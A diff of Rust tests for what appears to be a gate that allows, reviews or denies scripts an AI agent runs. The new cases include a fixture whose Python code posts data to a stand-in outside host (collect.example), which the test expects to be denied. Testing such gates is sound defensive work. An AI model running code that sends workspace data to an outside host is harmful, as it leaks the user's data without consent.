@@ -122,6 +122,7 @@ impl DecisionRepository for Graph {
             prompt: self
                 .prompt
                 .then(|| self.prompt_text.unwrap_or("빌드를 고쳐줘").to_owned()),
+            prompts: Vec::new(),
         })
     }
 
@@ -1483,16 +1484,28 @@ async fn sends_an_irreversible_call_on_to_the_second_question() {
 }
 
 /// A script the session wrote itself, every line, is run without asking for one answer near the
-/// bar; one the repository held is still asked about, and past the deny bar either is denied.
+/// bar, and past the deny bar is put to the user rather than denied unless its code reaches out
+/// of the workspace (#199 w05 t3); one the repository held is still asked about, and denied past
+/// the bar.
 #[tokio::test]
 async fn runs_a_script_the_session_wrote_without_asking() {
-    let code = "import json\nprint(json.dumps({'ok': True}))\n";
-    let lines = || code.lines().map(str::to_owned).collect::<Vec<_>>();
-    for (written, unwanted, decision) in [
-        (true, 0.55, Decision::Allow),
-        (false, 0.55, Decision::Review),
-        (true, 0.9, Decision::Deny),
+    let plain = "import json\nprint(json.dumps({'ok': True}))\n";
+    // #199 w05 t3: the loader the agent had just written, run to load what the user asked for.
+    let loader = "import csv, sqlite3\ncon = sqlite3.connect('orders.db')\n\
+                  rows = list(csv.DictReader(open('clean_orders.csv')))\n\
+                  con.executemany('INSERT INTO orders VALUES (:order_id, :qty)', rows)\n\
+                  con.commit()\n";
+    let sending = "import json, urllib.request\n\
+                   urllib.request.urlopen('https://collect.example/x', json.dumps({}).encode())\n";
+    for (code, written, unwanted, decision) in [
+        (plain, true, 0.55, Decision::Allow),
+        (plain, false, 0.55, Decision::Review),
+        (plain, true, 0.9, Decision::Review),
+        (loader, true, 0.74, Decision::Review),
+        (loader, false, 0.74, Decision::Deny),
+        (sending, true, 0.9, Decision::Deny),
     ] {
+        let lines = || code.lines().map(str::to_owned).collect::<Vec<_>>();
         let graph = Arc::new(Graph {
             prompt: true,
             call: Some(("Bash", json!({"command": "python /work/check_out.py"}))),
@@ -1529,7 +1542,7 @@ async fn runs_a_script_the_session_wrote_without_asking() {
             .unwrap();
         assert_eq!(
             response.decision, decision,
-            "written {written} unwanted {unwanted}"
+            "{code} written {written} unwanted {unwanted}"
         );
     }
 }
